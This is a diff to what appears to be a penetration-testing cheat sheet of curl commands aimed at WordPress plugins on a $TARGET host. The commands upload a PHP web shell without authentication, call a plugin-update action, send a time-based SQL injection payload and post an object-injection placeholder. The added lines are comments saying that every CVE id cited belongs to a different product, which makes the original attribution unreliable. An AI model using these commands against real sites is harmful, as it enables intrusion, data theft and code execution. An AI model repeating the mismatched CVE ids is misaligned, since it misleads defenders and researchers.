@@ -259,18 +259,22 @@ done
 
 ```bash
 # ElementsKit CVE-2023-6853 — Unauthenticated file upload (< 2.9.4)
+# ⚠ NVD-verified 2026-10-21: CVE-2023-6853 does NOT match this claim — NVD maps that id to kalcaddle KodExplorer SSRF (CWE-918, patched 4.52.01), a different product. Wrong CVE id; confirm the correct id for the ElementsKit unauth file-upload bug before citing.
 curl -sk -X POST "https://$TARGET/wp-json/elementskit/v1/widgets/upload-file" \
   -F "file=@shell.php" -F "type=image/png" | python3 -m json.tool
 
 # Revslider CVE-2024-2534 — Unauthenticated RCE via plugin update (< 6.6.20)
+# ⚠ NVD-verified 2026-10-21: CVE-2024-2534 does NOT match this claim — NVD maps that id to Online-College-Event-Hall-Reservation-System SQLi (CWE-89), a different product. Wrong CVE id; nearest real Slider Revolution issue found is CVE-2023-6528 (<6.6.19). Confirm before citing.
 curl -sk "https://$TARGET/wp-admin/admin-ajax.php?action=revslider_ajax_action&client_action=update_plugin"
 
 # WPDM CVE-2023-49753 — Unauthenticated SQLi (< 3.3.00)
+# ⚠ NVD-verified 2026-10-21: CVE-2023-49753 does NOT match this claim — NVD maps that id to spoonthemes Adifier System LFI/path traversal (CWE-22, <3.1.4), a different product. Wrong CVE id; nearest real WP Download Manager SQLi found is CVE-2021-25069 (<3.2.34). Confirm before citing.
 curl -sk "https://$TARGET/wp-json/wpdm/validate-captcha" \
   -H "Content-Type: application/json" \
   -d '{"captcha":"1'"'"' AND (SELECT 1234 FROM (SELECT(SLEEP(5)))a) AND '"'"'1'"'"'='"'"'1"}' | head -5
 
 # Gravity Forms CVE-2024-6115 — PHP object injection (< 2.8.2)
+# ⚠ NVD-verified 2026-10-21: CVE-2024-6115 does NOT match this claim — NVD maps that id to itsourcecode Simple Online Hotel Reservation System unrestricted upload (CWE-434), a different product. Wrong CVE id; no matching Gravity Forms object-injection CVE located. Confirm before citing.
 curl -sk "https://$TARGET/wp-json/gf/v2/forms" -X POST \
   -H "Content-Type: application/json" \
   -d '{"form":{"is_active":"<POP_GADGET_PAYLOAD>"}}' | python3 -m json.tool
